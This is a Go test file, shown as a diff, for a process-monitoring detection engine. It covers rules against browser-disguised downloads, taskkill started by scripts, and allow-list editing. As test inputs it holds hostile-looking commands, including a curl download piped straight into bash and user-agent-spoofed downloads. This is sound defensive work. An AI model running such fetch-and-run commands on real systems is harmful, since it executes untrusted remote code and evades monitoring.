@@ -1,0 +1,120 @@
+package rules
+
+import (
+	"path/filepath"
+	"testing"
+)
+
+func TestFakeBrowserDownload(t *testing.T) {
+	const ua = `"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/126.0 Safari/537.36"`
+	sys := `C:\Windows\System32\`
+	cases := []struct {
+		what, os, image, cmd string
+		rule                 string
+		min, max             int
+	}{
+		{"curl -A", "windows", sys + "curl.exe", `curl.exe -s -A ` + ua + ` -o C:\Users\bob\file.bin https://example.org/f`, "DL-FAKE-BROWSER", 40, 49},
+		{"curl header", "windows", sys + "curl.exe", `curl.exe -H "User-Agent: Mozilla/5.0 (X11)" https://example.org/f -o f.zip`, "DL-FAKE-BROWSER", 40, 49},
+		{"powershell option", "windows", sys + "WindowsPowerShell\\v1.0\\powershell.exe", `powershell -c "Invoke-WebRequest https://example.org/f -UserAgent 'Mozilla/5.0 (Windows NT 10.0)' -OutFile f.zip"`, "DL-FAKE-BROWSER", 40, 60},
+		{"plain curl", "windows", sys + "curl.exe", `curl.exe -L -o C:\Users\bob\file.zip https://example.org/file.zip`, "", 0, 0},
+		{"curl with its own name", "windows", sys + "curl.exe", `curl.exe -A "my-backup-script/1.2" https://example.org/api`, "", 0, 0},
+		{"a browser being itself", "windows", `C:\Program Files\Google\Chrome\Application\chrome.exe`, `chrome.exe --user-agent=` + ua + ` https://example.org`, "", 0, 0},
+
+		{"wget -U", "linux", "/usr/bin/wget", `wget -q -U ` + ua + ` -O /home/bob/f.tar https://example.org/f`, "NIX-DL-FAKE-BROWSER", 40, 49},
+		{"curl long option", "darwin", "/usr/bin/curl", `curl --user-agent ` + ua + ` -o /Users/bob/f.dmg https://example.org/f`, "NIX-DL-FAKE-BROWSER", 40, 49},
+		{"plain wget", "linux", "/usr/bin/wget", `wget https://example.org/file.tar.gz`, "", 0, 0},
+		{"curl with a login", "linux", "/usr/bin/curl", `curl -u bob:secret https://example.org/api`, "", 0, 0},
+	}
+	for _, c := range cases {
+		al := NewEngineFor(c.os).Evaluate(&Event{Kind: KindProc, Text: c.cmd, Fields: map[string]string{"cmdline": c.cmd, "image": c.image, "pid": "4242"}})
+		got := ""
+		if al != nil {
+			got = al.RuleID
+		}
+		if got != c.rule {
+			t.Errorf("%s (%s): got %q, want %q", c.what, c.os, got, c.rule)
+			continue
+		}
+		if al != nil && (al.Score < c.min || al.Score > c.max) {
+			t.Errorf("%s: score %d, want %d-%d", c.what, al.Score, c.min, c.max)
+		}
+	}
+	// fetched and run at once: whatever rule names it, the disguise must not lower the alarm
+	cmd := `curl -fsSL -A ` + ua + ` https://example.org/i.sh | bash`
+	al := NewEngineFor("linux").Evaluate(&Event{Kind: KindProc, Text: cmd, Fields: map[string]string{"cmdline": cmd, "image": "/usr/bin/bash", "pid": "4242"}})
+	if al == nil || al.Score < 58 {
+		t.Errorf("disguised download piped to a shell: %+v", al)
+	}
+}
+
+// A rule about what a script started: the exception keeps the command and the
+// script together, and the remedy stops the script, not the finished tool.
+func TestScriptStarterAllowAndFix(t *testing.T) {
+	const py = `C:\Users\bob\AppData\Local\Programs\Python\Python312\python.exe`
+	chain := `C:\Windows\System32\cmd.exe < ` + py + ` < C:\Windows\explorer.exe`
+	ev := func(cmd, ancestors, pids string) *Event {
+		return &Event{Kind: KindProc, Text: cmd, Fields: map[string]string{"cmdline": cmd, "image": `C:\Windows\System32\taskkill.exe`,
+			"parent": `C:\Windows\System32\cmd.exe`, "ancestors": ancestors, "ancestorpids": pids, "pid": "4242"}}
+	}
+	e := NewEngineFor("windows")
+	al := e.Evaluate(ev(`taskkill /F /IM chrome.exe`, chain, "500 < 600 < 700"))
+	if al == nil || al.RuleID != "LANG-KILL" {
+		t.Fatalf("want LANG-KILL, got %+v", al)
+	}
+	if al.Fix == nil || al.Fix.Target != "600" || al.Fix.Arg != py || al.Fix.Question != "Want me to stop python.exe?" {
+		t.Errorf("the remedy should stop the script (600): %+v", al.Fix)
+	}
+	if al.Allow == nil || al.Allow.By != ByCommand || al.Allow.Parent != "python.exe" || al.Allow.Text == "" {
+		t.Fatalf("the exception should be the command together with the script: %+v", al.Allow)
+	}
+
+	quiet := func(cmd, ancestors string) bool {
+		x := NewEngineFor("windows")
+		x.SetAllow([]Allow{*al.Allow})
+		return x.Evaluate(ev(cmd, ancestors, "")) == nil
+	}
+	if !quiet(`taskkill /F /IM chrome.exe`, chain) {
+		t.Error("the allowed command from the allowed script still warns")
+	}
+	if quiet(`taskkill /F /IM firefox.exe`, chain) {
+		t.Error("another command from the same script must still warn")
+	}
+	if quiet(`taskkill /F /IM chrome.exe`, `C:\Users\bob\Downloads\CodingTest.exe < C:\Windows\explorer.exe`) {
+		t.Error("the same command from another program must still warn")
+	}
+
+	// no process number known for the script: fall back to the tool itself
+	al2 := NewEngineFor("windows").Evaluate(ev(`taskkill /F /IM chrome.exe`, chain, ""))
+	if al2 == nil || al2.Fix == nil || al2.Fix.Target != "4242" {
+		t.Errorf("fallback remedy: %+v", al2)
+	}
+}
+
+func TestEditAllow(t *testing.T) {
+	path := filepath.Join(t.TempDir(), "allow.json")
+	a, err := AddAllow(path, Allow{Rule: "LOL-RUNDLL32", By: ByProgram, Program: "mytool", Label: "the program mytool"})
+	if err != nil {
+		t.Fatal(err)
+	}
+	b, _ := AddAllow(path, Allow{Rule: "LOL-RUNDLL32", By: ByProgram, Program: "other"})
+
+	got, found, err := EditAllow(path, a.N, func(x *Allow) error { x.Parent, x.Label = "explorer", ""; return nil })
+	if err != nil || !found || got.N != a.N || got.Parent != "explorer" || !got.Added.Equal(a.Added) {
+		t.Fatalf("edit: %+v found=%v err=%v", got, found, err)
+	}
+	list, _ := LoadAllow(path)
+	if len(list) != 2 || list[0].Parent != "explorer" || list[0].N != a.N {
+		t.Errorf("file after edit: %+v", list)
+	}
+	// turning it into a copy of another one is refused and changes nothing
+	if _, _, err := EditAllow(path, a.N, func(x *Allow) error { x.Program, x.Parent = "other", ""; return nil }); err == nil {
+		t.Error("a duplicate should be refused")
+	}
+	if list, _ = LoadAllow(path); list[0].Program != "mytool" {
+		t.Errorf("a refused edit changed the file: %+v", list)
+	}
+	if _, found, _ := EditAllow(path, 99, func(*Allow) error { return nil }); found {
+		t.Error("number 99 does not exist")
+	}
+	_ = b
+}
